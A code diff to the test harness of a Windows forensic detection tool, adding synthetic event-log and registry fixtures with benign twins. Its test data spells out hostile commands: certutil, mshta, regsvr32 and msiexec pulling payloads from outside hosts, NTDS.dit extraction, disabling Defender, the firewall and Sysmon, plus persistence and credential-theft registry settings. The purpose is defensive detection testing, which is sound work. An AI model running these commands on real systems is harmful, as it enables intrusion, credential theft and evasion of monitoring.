@@ -15,7 +15,7 @@ const COPY = "{1131f6aa-9c07-11d1-f79f-00c04fc2dcd2}", SPARE = "C:\\Windows\\Tem
 const ticket = { TargetUserName: "j.example@EXAMPLE.TEST", TargetDomainName: "EXAMPLE.TEST", Status: "0x0", IpAddress: "::ffff:10.0.0.31" };
 const rule = { RuleName: "Web Management", Direction: 1, Action: 3, LocalPorts: "8443", ApplicationPath: "", ModifyingUser: sid(ME), ModifyingApplication: "C:\\Windows\\System32\\netsh.exe" };
 const ran = (NewProcessName, CommandLine) => ({ ...by, TargetUserName: "-", TargetDomainName: "-", TargetUserSid: sid("S-1-0-0"), NewProcessName, CommandLine, ParentProcessName: "C:\\Windows\\System32\\cmd.exe" });
-const SYS = "C:\\Windows\\System32\\";
+const SYS = "C:\\Windows\\System32\\", INTEGRITY = "Microsoft-Windows-CodeIntegrity/Operational", DEFENDER = "Microsoft-Windows-Windows Defender/Operational";
 // [name, channel, number, provider, values, sid]. A name that starts with "no " is an ordinary record.
 const CASES = [
   ["dcsync", "Security", 4662, "", { ...by, Properties: "%%7688 " + COPY }], ["no dcsync", "Security", 4662, "", { ...machine, Properties: "%%7688 " + COPY }],
@@ -56,31 +56,86 @@ const CASES = [
   ["mailbox out", "MSExchange Management", 1, "", { 0: "New-MailboxExportRequest", 1: "-Mailbox \"j.example\" -FilePath \"\\\\127.0.0.1\\c$\\inetpub\\wwwroot\\a.aspx\"", 2: "EXAMPLE\\j.example" }], ["no mailbox out", "MSExchange Management", 1, "", { 0: "Get-Mailbox", 1: "", 2: "EXAMPLE\\a.example" }],
   ["lsass read", SYSMON + "/Operational", 10, "", { SourceImage: "C:\\ProgramData\\a.exe", TargetImage: SYS + "lsass.exe", GrantedAccess: "0x1410", SourceUser: "EXAMPLE\\j.example" }], ["no lsass read", SYSMON + "/Operational", 10, "", { SourceImage: "C:\\Program Files\\Example Antivirus\\scan.exe", TargetImage: SYS + "lsass.exe", GrantedAccess: "0x1410" }], ["no lsass peek", SYSMON + "/Operational", 10, "", { SourceImage: "C:\\ProgramData\\a.exe", TargetImage: SYS + "lsass.exe", GrantedAccess: "0x1000" }],
   ["older time", SYSMON + "/Operational", 2, "", { Image: "C:\\ProgramData\\a.exe", TargetFilename: "C:\\Windows\\b.exe", CreationUtcTime: "2019-01-01 10:00:00.000", PreviousCreationUtcTime: "2026-03-13 23:00:00.000" }], ["no older time", SYSMON + "/Operational", 2, "", { Image: "C:\\ProgramData\\a.exe", TargetFilename: "C:\\Windows\\b.exe", CreationUtcTime: "2026-03-13 22:59:00.000", PreviousCreationUtcTime: "2026-03-13 23:00:00.000" }],
+  // from MITRE ATT&CK, Sigma and the LOLBAS project: see THREAT-DATA.md
+  ["tool service", "System", 7045, "Service Control Manager", { ServiceName: "BTOBTO", ImagePath: "%COMSPEC% /Q /c echo dir ^> \\\\127.0.0.1\\C$\\__output 2^>^&1 > %TEMP%\\execute.bat & %COMSPEC% /Q /c %TEMP%\\execute.bat", ServiceType: "user mode service", StartType: "demand start", AccountName: "LocalSystem" }],
+  ["tool service, renamed", "System", 7045, "Service Control Manager", { ServiceName: "abcdef", ImagePath: "cmd.exe /c echo abcdef > \\\\.\\pipe\\abcdef", ServiceType: "user mode service", StartType: "demand start", AccountName: "LocalSystem" }],
+  ["ordinary service", "System", 7045, "Service Control Manager", { ServiceName: "Example Updater", ImagePath: "\"C:\\Program Files\\Example\\updater.exe\" /svc", ServiceType: "user mode service", StartType: "auto start", AccountName: "LocalSystem" }],
+  ["tool pipe", SYSMON + "/Operational", 17, "", { PipeName: "\\postex_ab12", Image: "C:\\ProgramData\\a.exe", User: "EXAMPLE\\j.example" }], ["no tool pipe", SYSMON + "/Operational", 17, "", { PipeName: "\\mojo.1234.5678.90", Image: "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe" }], ["no tool pipe opened", SYSMON + "/Operational", 18, "", { PipeName: "\\lsass", Image: SYS + "svchost.exe" }],
+  ["driver stopped", INTEGRITY, 3077, "", { "File Name": "\\Device\\HarddiskVolume3\\ProgramData\\weak.sys", "Process Name": "System", PolicyName: "Microsoft Windows Driver Policy" }], ["driver loaded", INTEGRITY, 3021, "", { FileNameLength: "40", FileNameBuffer: "\\Device\\HarddiskVolume3\\Windows\\Temp\\old.sys" }],
+  ["no driver stopped", INTEGRITY, 3077, "", { "File Name": "\\Device\\HarddiskVolume3\\Program Files\\Example\\helper.dll", "Process Name": "a.exe", PolicyName: "VerifiedAndReputableDesktop" }], ["no driver", INTEGRITY, 3085, "", { FileNameBuffer: "a.sys" }],
+  ["behaviour stopped", DEFENDER, 1121, "", { ID: "D4F940AB-401B-4EFC-AADC-AD5F3C50688A", Path: SYS + "cmd.exe", "Process Name": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", User: "EXAMPLE\\j.example" }],
+  ["behaviour noted", DEFENDER, 1122, "", { ID: "A8F5898E-1DC8-49A9-9878-85004B8A61E6", Path: "C:\\inetpub\\wwwroot\\a.aspx", "Process Name": SYS + "inetsrv\\w3wp.exe", User: "NT AUTHORITY\\SYSTEM" }],
+  ["no behaviour stopped", DEFENDER, 1121, "", { ID: "9E6C4E1F-7D60-472F-BA1A-A39EF669E4B2", Path: SYS + "lsass.exe", "Process Name": "C:\\Program Files\\Example\\updater.exe", User: "NT AUTHORITY\\SYSTEM" }],
   ["injected", SYSMON + "/Operational", 8, "", { SourceImage: "C:\\ProgramData\\a.exe", TargetImage: SYS + "notepad.exe" }], ["no injected", SYSMON + "/Operational", 8, "", { SourceImage: SYS + "csrss.exe", TargetImage: SYS + "cmd.exe" }],
 ];
 
-const says = {}, bytesOf = (cases) => evtx.log({ channel: cases[0][1], computer: "DC01.example.test", events: cases.map(([, , id, provider, data, who], i) => ({ id, t: T + CASES.indexOf(cases[i]) * 60, provider: provider || cases[0][1].split("/")[0], sid: who || "S-1-5-18", data })) });
+// Commands, each tried alone against the rules that read commands: [the rule it has to give, or "", the program, the command].
+const COMMANDS = [
+  ["ev-cred-command", "rdrleakdiag.exe", "rdrleakdiag.exe /p 640 /o C:\\Windows\\Temp /fullmemdmp /wait 1"], ["", "rdrleakdiag.exe", "rdrleakdiag.exe /p 4120 /o C:\\Logs"],
+  ["ev-cred-command", "wbadmin.exe", "wbadmin start recovery -version:03/14/2026-01:00 -itemtype:file -items:c:\\windows\\ntds\\ntds.dit -recoverytarget:C:\\Temp"], ["", "wbadmin.exe", "wbadmin start backup -backupTarget:E: -include:C: -quiet"],
+  ["ev-cred-command", "findstr.exe", "findstr /S /I cpassword \\\\example.test\\sysvol\\example.test\\policies\\*.xml"], ["", "findstr.exe", "findstr /S /I error C:\\Logs\\*.log"],
+  ["ev-cred-command", "a.exe", "a.exe privilege::debug token::elevate exit"],
+  ["ev-recovery", "powershell.exe", "powershell Disable-ComputerRestore -Drive C:\\"],
+  ["ev-cover-command", "fltmc.exe", "fltmc unload SysmonDrv"], ["", "fltmc.exe", "fltmc instances"], ["ev-cover-command", "reg.exe", "reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\MiniNt"], ["ev-cover-command", "logman.exe", "logman stop EventLog-Security -ets"],
+  ["ev-blind-command", "bcdedit.exe", "bcdedit /set {default} safeboot network"], ["", "bcdedit.exe", "bcdedit /enum"], ["ev-blind-command", "netsh.exe", "netsh advfirewall set allprofiles state off"], ["", "netsh.exe", "netsh advfirewall show allprofiles"],
+  ["ev-blind-command", "sc.exe", "sc stop WinDefend"], ["", "sc.exe", "sc query WinDefend"], ["ev-blind-command", "taskkill.exe", "taskkill /f /im SentinelAgent.exe"], ["", "taskkill.exe", "taskkill /im notepad.exe"],
+  ["ev-proxy", "certutil.exe", "certutil -urlcache -split -f https://203.0.113.9/a.txt C:\\ProgramData\\a.exe"], ["", "certutil.exe", "certutil -hashfile C:\\Tools\\a.exe SHA256"], ["ev-proxy", "mshta.exe", "mshta https://files.example/a.hta"], ["", "mshta.exe", "mshta C:\\Program Files\\Example\\welcome.hta"],
+  ["ev-proxy", "regsvr32.exe", "regsvr32 /s /n /u /i:https://files.example/a.sct scrobj.dll"], ["", "regsvr32.exe", "regsvr32 /s C:\\Program Files\\Example\\a.dll"], ["ev-proxy", "rundll32.exe", "rundll32.exe dfshim.dll,ShOpenVerbApplication https://files.example/a.application"], ["", "rundll32.exe", "rundll32.exe shell32.dll,Control_RunDLL desk.cpl"],
+  ["ev-process", "MpCmdRun.exe", "MpCmdRun.exe -DownloadFile -url https://files.example/a.exe -path C:\\ProgramData\\a.exe"], ["", "MpCmdRun.exe", "MpCmdRun.exe -Scan -ScanType 1"], ["ev-proxy", "msiexec.exe", "msiexec /q /i https://files.example/a.msi"], ["", "msiexec.exe", "msiexec /i C:\\Install\\a.msi /qn"],
+  ["ev-proxy", "wmic.exe", "wmic /node:10.0.0.5 process call create \"cmd /c whoami\""], ["", "wmic.exe", "wmic os get caption"], ["ev-proxy", "ssh.exe", "ssh -o ProxyCommand=\"mshta.exe a\" a"], ["", "ssh.exe", "ssh j.example@fs01.example.test"], ["ev-proxy", "conhost.exe", "conhost.exe --headless cmd /c a.bat"], ["", "conhost.exe", "conhost.exe 0xffffffff -ForceV1"],
+];
+
+const says = {}, bytesOf = (cases, commands = []) => evtx.log({ channel: cases[0][1], computer: "DC01.example.test", events: cases.map(([, , id, provider, data, who], i) => ({ id, t: T + CASES.indexOf(cases[i]) * 60, provider: provider || cases[0][1].split("/")[0], sid: who || "S-1-5-18", data }))
+  .concat(commands.map(([, name, line], i) => ({ id: 4688, t: T + (i + 10) * 86400, provider: "Security", sid: "S-1-5-18", data: ran(SYS + name, line) }))) }); // a day apart, so that nothing else is near
 for (const one of CASES) {
   const got = TRAWL_READ.evtx.read(bytesOf([one]), { name: one[1].replace("/", "%4") + ".evtx" });
   says[one[0]] = got.events.map((e) => [e.kind, e.what, e.who, e.path, e.command || "", e.detail]);
 }
 const files = [], LOGS = "C/Windows/System32/winevt/Logs/";
-for (const channel of new Set(CASES.map((c) => c[1]))) files.push([LOGS + channel.replace("/", "%4") + ".evtx", bytesOf(CASES.filter((c) => c[1] === channel))]);
+for (const channel of new Set(CASES.map((c) => c[1]))) files.push([LOGS + channel.replace("/", "%4") + ".evtx", bytesOf(CASES.filter((c) => c[1] === channel), channel === "Security" ? COMMANDS : [])]);
 
 // ---- the registry's part
 const S = "ControlSet001\\", U = "Software\\", at = (n) => T + 86400 + n * 60;
 const trust = (last) => { const d = new Uint8Array(24), v = new DataView(d.buffer); v.setBigUint64(0, (BigInt(at(0)) + 11644473600n) * 10000000n, true); d.set(last, 20); return d; };
 const hives = {
   "C/Windows/System32/config/SYSTEM": ["SYSTEM", { Select: { values: { Current: 1 } }, [S + "Control\\ComputerName\\ComputerName"]: { values: { ComputerName: "DC01" } }, [S + "Services\\Tcpip"]: { values: {} },
-    [S + "Services\\PortProxy\\v4tov4\\tcp"]: { t: at(1), values: { "0.0.0.0/8443": "10.0.0.31/3389" } }, [S + "Services\\CertSvc\\Configuration\\EXAMPLE-CA\\PolicyModules\\CertificateAuthority_MicrosoftDefault.Policy"]: { t: at(2), values: { EditFlags: 0x15014e | 0x40000 } } }],
+    [S + "Services\\PortProxy\\v4tov4\\tcp"]: { t: at(1), values: { "0.0.0.0/8443": "10.0.0.31/3389" } }, [S + "Services\\CertSvc\\Configuration\\EXAMPLE-CA\\PolicyModules\\CertificateAuthority_MicrosoftDefault.Policy"]: { t: at(2), values: { EditFlags: 0x15014e | 0x40000 } },
+    // Each list has Windows' own entries, and one that is not.
+    [S + "Control\\Lsa"]: { t: at(8), values: { "Security Packages": ['""', "kerberos", "msv1_0", "mimilib"], "Notification Packages": ["scecli", "C:\\ProgramData\\filter"], "Authentication Packages": ["msv1_0"], DisableRestrictedAdmin: 0, LimitBlankPasswordUse: 1 } },
+    [S + "Control\\SecurityProviders\\WDigest"]: { t: at(9), values: { UseLogonCredential: 1 } }, [S + "Control\\MiniNt"]: { t: at(10), values: {} },
+    [S + "Control\\Session Manager"]: { t: at(8), values: { BootExecute: ["autocheck autochk *"] } }, [S + "Control\\Session Manager\\AppCertDlls"]: { t: at(8), values: { a: "C:\\ProgramData\\cert.dll" } },
+    [S + "Control\\Print\\Monitors\\Local Port"]: { values: { Driver: "localspl.dll" } }, [S + "Control\\Print\\Monitors\\Example Printer"]: { t: at(8), values: { Driver: "exmon.dll" } }, [S + "Control\\Print\\Monitors\\Other"]: { t: at(8), values: { Driver: "C:\\ProgramData\\mon.dll" } },
+    [S + "Services\\W32Time\\TimeProviders\\NtpClient"]: { values: { DllName: "%systemroot%\\system32\\w32time.dll", Enabled: 1 } }, [S + "Services\\W32Time\\TimeProviders\\Clock"]: { t: at(8), values: { DllName: "C:\\Windows\\System32\\clock.dll", Enabled: 1 } },
+    [S + "Control\\NetworkProvider\\Order"]: { values: { ProviderOrder: "RDPNP,LanmanWorkstation,Spy" } }, [S + "Services\\LanmanWorkstation\\NetworkProvider"]: { values: { ProviderPath: "%SystemRoot%\\System32\\ntlanman.dll" } }, [S + "Services\\Spy\\NetworkProvider"]: { t: at(8), values: { ProviderPath: "%SystemRoot%\\System32\\spy.dll" } },
+    [S + "Services\\WinSock2\\Parameters"]: { values: { AutodialDLL: "C:\\Windows\\System32\\rasadhlp.dll" } }, [S + "Control\\Terminal Server"]: { values: { fDenyTSConnections: 0 } }, [S + "Control\\Terminal Server\\WinStations\\RDP-Tcp"]: { t: at(8), values: { UserAuthentication: 0 } } }],
   "C/Windows/System32/config/SOFTWARE": ["SOFTWARE", { "Microsoft\\Windows NT\\CurrentVersion": { values: { ProductName: "Windows Server 2022" } }, "Microsoft\\Windows\\CurrentVersion\\Run": { values: {} },
-    "Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe": { t: at(3), values: { MonitorProcess: "C:\\ProgramData\\a.exe", ReportingMode: 1 } } }],
-  "C/Users/j.example/NTUSER.DAT": ["NTUSER.DAT", { [U + "Microsoft\\Windows\\CurrentVersion\\Explorer"]: { values: {} }, [U + "Sysinternals\\PsExec"]: { t: at(4), values: { EulaAccepted: 1 } }, [U + "Sysinternals\\ZoomIt"]: { t: at(4), values: { EulaAccepted: 1 } }, [U + "Sysinternals\\ProcDump"]: { t: at(4), values: { EulaAccepted: 0 } },
+    "Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe": { t: at(3), values: { MonitorProcess: "C:\\ProgramData\\a.exe", ReportingMode: 1 } },
+    "Microsoft\\Windows NT\\CurrentVersion\\Windows": { t: at(8), values: { AppInit_DLLs: "C:\\ProgramData\\init.dll", LoadAppInit_DLLs: 1 } }, "Wow6432Node\\Microsoft\\Windows NT\\CurrentVersion\\Windows": { values: { AppInit_DLLs: "", LoadAppInit_DLLs: 0 } },
+    "Microsoft\\Active Setup\\Installed Components\\{a0000001}": { t: at(8), values: { StubPath: "C:\\Users\\Public\\setup.exe" } }, "Microsoft\\Active Setup\\Installed Components\\{a0000002}": { values: { StubPath: "C:\\Windows\\System32\\Rundll32.exe C:\\Windows\\System32\\mscories.dll,Install" } }, "Microsoft\\Active Setup\\Installed Components\\{a0000003}": { values: { StubPath: "\"C:\\Program Files\\Google\\Chrome\\Application\\1.2.3\\Installer\\chrmstp.exe\" --configure-user-settings" } },
+    "Microsoft\\NetSh": { t: at(8), values: { 2: "ifmon.dll", 4: "newhelper.dll", a: "C:\\ProgramData\\netsh.dll" } },
+    "Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList": { t: at(8), values: { support: 0, "b.example": 1 } },
+    "Microsoft\\Windows\\CurrentVersion\\Policies\\System": { t: at(8), values: { EnableLUA: 1, LocalAccountTokenFilterPolicy: 1 } }, "Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging": { values: { EnableScriptBlockLogging: 1 } } }],
+  "C/Users/j.example/NTUSER.DAT": ["NTUSER.DAT", { [U + "Microsoft\\Windows\\CurrentVersion\\Explorer"]: { values: {} }, Environment: { t: at(8), values: { TEMP: "%USERPROFILE%\\AppData\\Local\\Temp", UserInitMprLogonScript: "C:\\ProgramData\\logon.bat" } }, "Control Panel\\Desktop": { values: { "SCRNSAVE.EXE": "C:\\Windows\\system32\\scrnsave.scr" } }, [U + "Microsoft\\Windows Script\\Settings"]: { t: at(8), values: { AmsiEnable: 0 } },
+    [U + "Sysinternals\\PsExec"]: { t: at(4), values: { EulaAccepted: 1 } }, [U + "Sysinternals\\ZoomIt"]: { t: at(4), values: { EulaAccepted: 1 } }, [U + "Sysinternals\\ProcDump"]: { t: at(4), values: { EulaAccepted: 0 } },
     [U + "Microsoft\\Windows\\CurrentVersion\\Lxss\\{a0000001-0000-4000-8000-000000000001}"]: { t: at(5), values: { DistributionName: "Ubuntu", BasePath: "\\\\?\\C:\\Users\\j.example\\AppData\\Local\\wsl\\{a0000001}" } },
     [U + "Microsoft\\Office\\16.0\\Word\\Security\\Trusted Documents\\TrustRecords"]: { t: at(6), values: { "file:///C:/Users/j.example/Downloads/invoice.docm": trust([255, 255, 255, 127]), "%USERPROFILE%/Documents/notes.docx": trust([1, 0, 0, 0]) } } }],
   "C/Users/j.example/AppData/Local/Microsoft/Windows/UsrClass.dat": ["UsrClass.dat", { "Local Settings\\Software": { values: {} },
     "CLSID\\{a0000001-0000-4000-8000-000000000002}\\InprocServer32": { t: at(7), values: { "": "C:\\Users\\j.example\\AppData\\Roaming\\a.dll" } }, "CLSID\\{a0000001-0000-4000-8000-000000000003}\\InprocServer32": { t: at(7), values: { "": "C:\\Windows\\System32\\shell32.dll" } } }],
 };
+// What an ordinary Windows has in the same places. It must give nothing, whatever the values are called.
+const stock = {
+  SYSTEM: { Select: { values: { Current: 1 } }, [S + "Services\\Tcpip"]: { values: {} }, [S + "Control\\MiniNtx"]: { values: {} },
+    [S + "Control\\Lsa"]: { values: { "Security Packages": ['""'], "Notification Packages": ["rassfm", "scecli"], "Authentication Packages": ["msv1_0"], LimitBlankPasswordUse: 1 } }, [S + "Control\\Lsa\\OSConfig"]: { values: { "Security Packages": ["kerberos", "msv1_0", "schannel", "wdigest", "tspkg", "pku2u", "cloudap"] } },
+    [S + "Control\\SecurityProviders\\WDigest"]: { values: { UseLogonCredential: 0 } }, [S + "Control\\Session Manager"]: { values: { BootExecute: ["autocheck autochk /q /v *"] } },
+    ...Object.fromEntries(Object.entries({ Appmon: "AppMon.dll", "Local Port": "localspl.dll", "Microsoft Shared Fax Monitor": "FXSMON.DLL", "Standard TCP/IP Port": "tcpmon.dll", "USB Monitor": "usbmon.dll", "WSD Port": "APMon.dll" }).map(([name, Driver]) => [S + "Control\\Print\\Monitors\\" + name, { values: { Driver } }])),
+    [S + "Services\\W32Time\\TimeProviders\\NtpServer"]: { values: { DllName: "%systemroot%\\system32\\w32time.dll" } }, [S + "Services\\W32Time\\TimeProviders\\VMICTimeProvider"]: { values: { DllName: "%SystemRoot%\\System32\\vmictimeprovider.dll" } },
+    [S + "Control\\Terminal Server"]: { values: { fDenyTSConnections: 1 } }, [S + "Control\\Terminal Server\\WinStations\\RDP-Tcp"]: { values: { UserAuthentication: 0 } } },
+  SOFTWARE: { "Microsoft\\Windows NT\\CurrentVersion": { values: { ProductName: "Windows 11 Pro" } }, "Microsoft\\Windows\\CurrentVersion\\Run": { values: {} }, "Microsoft\\Windows NT\\CurrentVersion\\Windows": { values: { AppInit_DLLs: "", LoadAppInit_DLLs: 0 } },
+    ...Object.fromEntries(["U", "/UserInstall", "%SystemRoot%\\system32\\unregmp2.exe /FirstLogon", "C:\\Windows\\System32\\ie4uinit.exe -UserConfig", '"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\1.2.3\\Installer\\setup.exe" --configure-user-settings --verbose-logging --system-level --msedge'].map((StubPath, i) => ["Microsoft\\Active Setup\\Installed Components\\{b000000" + i + "}", { values: { StubPath } }])),
+    "Microsoft\\NetSh": { values: { 2: "ifmon.dll", 4: "rasmontr.dll" } }, "Microsoft\\Windows\\CurrentVersion\\Policies\\System": { values: { EnableLUA: 1, ConsentPromptBehaviorAdmin: 5 } } },
+};
+const quiet = Object.entries(stock).flatMap(([name, keys]) => (TRAWL_READ.registry.read(reg.hive({ keys }), { name, path: "C/Windows/System32/config/" + name }).events || []).map((e) => [e.kind, e.detail]));
+if (!Object.entries(stock).every(([name, keys]) => TRAWL_READ.registry.read(reg.hive({ keys }), { name, path: "C/Windows/System32/config/" + name }).records)) throw new Error("the ordinary hives were not read");
 const registry = [];
 for (const [where, [name, keys]] of Object.entries(hives)) {
   const bytes = reg.hive({ keys });
@@ -94,8 +149,9 @@ global.postMessage = (d) => {
   if (d.type === "done") return global.onmessage({ data: { type: "findings", id: 1 } });
   if (!d.id) return;
   if (d.error) stop(d.error);
-  const found = d.result.findings.map((f) => [f.rule, f.name || "", f.calm || "", f.count || 1]);
-  process.stdout.write(JSON.stringify({ says, registry, found }), () => process.exit(0));
+  const found = d.result.findings.filter((f) => !f.event || !COMMANDS.some(([, , line]) => line === f.event.command)).map((f) => [f.rule, f.name || "", f.calm || "", f.count || 1]);
+  const commands = COMMANDS.map(([want, , line]) => [want, line, d.result.findings.filter((f) => f.event && f.event.command === line).map((f) => f.rule)]);
+  process.stdout.write(JSON.stringify({ says, registry, quiet, found, commands }), () => process.exit(0));
 };
 window.JEB_WORKER();
 global.onmessage({ data: { type: "load", rules: window.JEB_RULES, includeDeleted: false, files: files.map(([p, b]) => ({ path: p, file: new File([b], p.split("/").pop()) })) } });
